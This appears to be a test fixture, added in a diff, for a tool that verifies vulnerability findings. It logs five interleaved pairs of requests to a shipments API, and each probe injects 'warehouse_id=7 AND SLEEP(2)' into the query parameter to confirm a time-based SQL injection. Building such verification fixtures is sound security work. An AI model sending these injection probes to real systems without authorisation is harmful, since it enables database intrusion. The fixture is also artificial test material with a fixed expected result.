@@ -1,0 +1,215 @@
+{
+  "id": "tp-backfill-query-diff-timing-dose-tp",
+  "side": "tp",
+  "source": "adversarial_regression",
+  "archetype": "query-differential-timing-dose",
+  "description": "The shipment list interpolates the warehouse_id database query parameter, so the two second dose delays every probe and the zero dose none. Paired with tp-backfill-query-diff-timing-dose-fp: same requests, only the responses differ.",
+  "covers": {
+    "files": [
+      "src/server/kernel/receipts/proof-receipt-9.ts"
+    ],
+    "classes": [
+      "timing",
+      "timing_dose",
+      "sqli"
+    ]
+  },
+  "canonicalLabel": {
+    "cwe": "CWE-89",
+    "category": "sqli",
+    "title": "Delay differential in a shipment filter",
+    "impact": "The warehouse filter evaluates the supplied delay expression: a two second dose adds two seconds, a zero dose none.",
+    "claimedImpact": "injection",
+    "claimedBoundary": "other",
+    "vulnClass": "timing",
+    "injectionFamily": "sqli"
+  },
+  "freeTextLabel": {
+    "title": "Delay differential in a shipment filter"
+  },
+  "paths": {
+    "replay": false,
+    "floorReceipt": false,
+    "evaluateClaims": false,
+    "composite": false,
+    "floorInjectionRecipe": false,
+    "proofReceipt": true
+  },
+  "expected": {
+    "confirmed": true
+  },
+  "personas": [],
+  "exchanges": [
+    {
+      "id": "zero1",
+      "arm": "control",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(0)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 31,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5a10"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "dose1",
+      "arm": "probe",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(2)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 2047,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5a35"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "zero2",
+      "arm": "control",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(0)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 27,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5a5a"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "dose2",
+      "arm": "probe",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(2)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 2061,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5a7f"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "zero3",
+      "arm": "control",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(0)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 38,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5aa4"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "dose3",
+      "arm": "probe",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(2)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 2039,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5ac9"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "zero4",
+      "arm": "control",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(0)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 29,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5aee"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "dose4",
+      "arm": "probe",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(2)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 2088,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5b13"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "zero5",
+      "arm": "control",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(0)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 34,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5b38"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    },
+    {
+      "id": "dose5",
+      "arm": "probe",
+      "method": "GET",
+      "pathAndQuery": "/api/shipments?warehouse_id=7%20AND%20SLEEP(2)&status=open",
+      "persona": null,
+      "status": 200,
+      "durationMs": 2052,
+      "mediaType": "application/json",
+      "responseHeaders": {
+        "content-type": "application/json; charset=utf-8",
+        "cache-control": "no-store",
+        "x-request-id": "rq-5b5d"
+      },
+      "body": "{\"shipments\":[],\"total\":0}"
+    }
+  ],
+  "proofReceipt": {
+    "vulnClass": "timing",
+    "param": "warehouse_id",
+    "targetMethod": "GET",
+    "targetPathAndQuery": "/api/shipments",
+    "timingChallenge": {
+      "family": "sqli",
+      "delayMs": 2000
+    },
+    "claimedDelta": "Five interleaved pairs: about 2 s with the two second dose against about 30 ms with the zero dose."
+  }
+}
